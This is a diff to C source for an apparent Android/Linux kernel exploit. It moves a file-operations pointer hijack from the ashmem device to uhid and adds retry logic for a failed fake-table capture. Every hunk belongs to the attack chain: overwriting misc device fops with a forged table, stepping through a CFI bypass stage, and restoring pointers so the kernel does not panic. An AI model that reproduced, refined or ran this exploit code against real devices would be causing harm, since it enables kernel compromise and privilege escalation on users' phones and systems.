@@ -354,7 +354,7 @@ int try_cfi_stage(void) {
     return 0;
   }
 
-  uintptr_t misc_fops = canon_addr(ASHMEM_MISC_FOPS);
+  uintptr_t misc_fops = canon_addr(UHID_MISC_FOPS);
   uint64_t pre_fops = 0;
   ssize_t pre_rb = configfs_read_once(fd, misc_fops, &pre_fops, sizeof(pre_fops));
   if (pre_rb != (ssize_t)sizeof(pre_fops) || pre_fops != fake_fops) {
@@ -405,7 +405,7 @@ int try_cfi_stage(void) {
     goto fail;
   }
 
-  uint64_t original_fops = canon_addr(ASHMEM_FOPS);
+  uint64_t original_fops = canon_addr(UHID_FOPS);
   pr_info("cfi step: restore misc_fops=%016zx <- %016llx\n", misc_fops,
           (unsigned long long)original_fops);
   ssize_t restore =
@@ -2066,7 +2066,7 @@ int try_cfi_stage(void) {
   uint64_t after = 0;
   ssize_t ra = configfs_read_once(fd, misc_fops, &after, sizeof(after));
   fops_after = after;
-  if (ra != (ssize_t)sizeof(after) || after != canon_addr(ASHMEM_FOPS)) {
+  if (ra != (ssize_t)sizeof(after) || after != canon_addr(UHID_FOPS)) {
     cfi_last_step = 6;
     cfi_last_errno = errno;
     goto fail;
@@ -2095,6 +2095,23 @@ fail:
              "write_ret=%zd restore_ret=%zd owner_ret=%zd attempts=%d\n",
              cfi_last_step, cfi_last_errno, dirty, can_read_back, cfi_write_ret,
              cfi_restore_ret, cfi_owner_ret, cfi_attempts);
+  if (cfi_last_step == 4 && pre_rb != (ssize_t)sizeof(pre_fops)) {
+    /* Spare-target (uhid) capture miss: the RB write installed fake_fops but
+     * the reclaimed payload page did not contain our table, so opening
+     * /dev/uhid yields a NULL unlocked_ioctl (ENOTTY).  /dev/ashmem was never
+     * touched, so the kernel is not poisoned; the next loop iteration's RB
+     * write replaces uhid_misc.fops with a fresh payload page.  Limit
+     * in-process retries, then let the supervisor retry / setup reboot. */
+    static int badcap_retries;
+    badcap_retries++;
+    pr_warning("cfi: fake page missing at precheck; safe retry %d/4 (uhid target; ashmem untouched)\n",
+               badcap_retries);
+    if (badcap_retries >= 4) {
+      atomic_store(&exploit_abort, 1);
+    }
+    SYSCHK(close(fd));
+    return 0;
+  }
   /* dirty only tracks THIS stage's write; the exp64 chain already installed
    * fake_fops into ashmem_misc.fops before CFI ever ran (g_exp64_pid set on
    * chain completion).  A step-4 ENOTTY with dirty=0 left the fake table
@@ -2102,7 +2119,7 @@ fail:
    * -> Oops panic (pstore 170s).  Restore whenever the chain landed. */
   int restore_ok = not_hijacked || !(dirty || g_exp64_pid > 0);
   if (!restore_ok) {
-    uint64_t original_fops_fail = canon_addr(ASHMEM_FOPS);
+    uint64_t original_fops_fail = canon_addr(UHID_FOPS);
     /* A single pwrite occasionally returns EINVAL after the failed chain
      * (stale forged buffer); retry a few times before declaring poison. */
     for (int i = 0; i < 3 && !restore_ok; i++) {
